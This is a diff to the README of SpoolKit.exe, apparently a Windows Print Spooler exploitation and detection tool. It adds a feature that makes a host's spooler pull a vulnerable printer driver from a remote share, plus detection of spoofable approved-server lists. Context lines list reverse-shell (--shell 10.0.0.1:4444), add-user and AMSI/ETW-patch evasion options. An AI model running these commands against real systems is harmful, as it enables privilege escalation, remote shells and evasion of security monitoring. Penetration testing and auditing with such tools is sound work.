@@ -17,7 +17,7 @@ for the target.
 | A4 | SpoolFool (spool-dir DLL plant) | CVE-2022-21999 |
 | B1 | Config DLL-load (Point & Print) | — |
 | B5 | MITM / approved-server spoof (detect-only) | — |
-| B3/B4 | BYOVD / GDL traversal | CVE-2021-35449 |
+| B3/B4 | BYOVD / GDL traversal | CVE-2021-35449 / 38085 / 19363 |
 
 Each vector is classified `not-vulnerable` / `vulnerable-not-exploitable` /
 `EXPLOITABLE` / `confirmed`, with evidence (patch build, Point-and-Print policy values,
@@ -34,6 +34,11 @@ spooler state, installed drivers).
   `--add-user`, `--shell` (reverse PowerShell), `--beacon`.
 - **Machine output** — `--machine` / `--quiet` + exit codes (0/1/2) for scripting.
 - **Remote triage** — `--scan <cidr>` (SMB/445 reachability).
+- **BYOVD delivery** — `--byovd "\\server\share"` installs a remote printer so the
+  spooler pulls a vulnerable driver (Concealed Position style); chain with `--exploit gdl`.
+- **MITM detection** — reads `PackagePointAndPrintOnly`, `PackagePointAndPrintServerList`
+  and the approved-server `ListofServers` to flag the DNS-spoofable approved-server list
+  (itm4n's "PrintNightmare is not Over Yet").
 - **Evasion** — XOR-obfuscated embedded payload + `--evasion` AMSI/ETW patch.
 - **Cleanup** — auto + standalone `--cleanup`; the payload removes its own driver
   registration as SYSTEM (so a non-admin run leaves no driver behind).
@@ -51,6 +56,7 @@ SpoolKit.exe --help
   SpoolKit.exe --exploit classic --shell 10.0.0.1:4444
   SpoolKit.exe --exploit all --machine --quiet        # script across hosts
   SpoolKit.exe --scan 10.0.0.0/24
+  SpoolKit.exe --byovd \\server\share --exploit gdl   # pull + exploit a vulnerable driver
 ```
 
 Exit codes: `0` = exploitable/exploited, `1` = not exploitable/blocked, `2` = error.
@@ -94,8 +100,15 @@ so the exploit succeeds as admin regardless.
 
 ## Notes / limitations
 
+- **BYOVD drivers detected**: Lexmark Universal v2 (ACIDDAMAGE / CVE-2021-35449), Canon TR150
+  series (RADIANTDAMAGE / CVE-2021-38085), PCL6 Driver for Universal Print (POISONDAMAGE /
+  CVE-2019-19363). SLASHINGDAMAGE (CVE-2020-1300) is not detected — it is patched and
+  mechanism-different (CopyFiles-based).
 - **GDL (BYOVD)** is client-side — on a server the `AddPrinter` trigger is access-denied
-  for standard users.
+  for standard users (the `--exploit gdl` trigger; `--byovd` delivery still works from a
+  server to pull the driver).
+- **MITM / approved-server spoof** is detect-only — the exploit is a network attack (DNS
+  spoofing), out of the local-only scope.
 - **SpoolFool** full exploitation is detect-only on patched builds; it needs a
   pre-Feb-2022 target (Server 2022 < 20348.500, Win10 21H2 < 19044.1526, Server 2019 < 17763.2458).
 - **`--scan`** is TCP/445 reachability only; full MS-RPRN patch-status fingerprinting is a
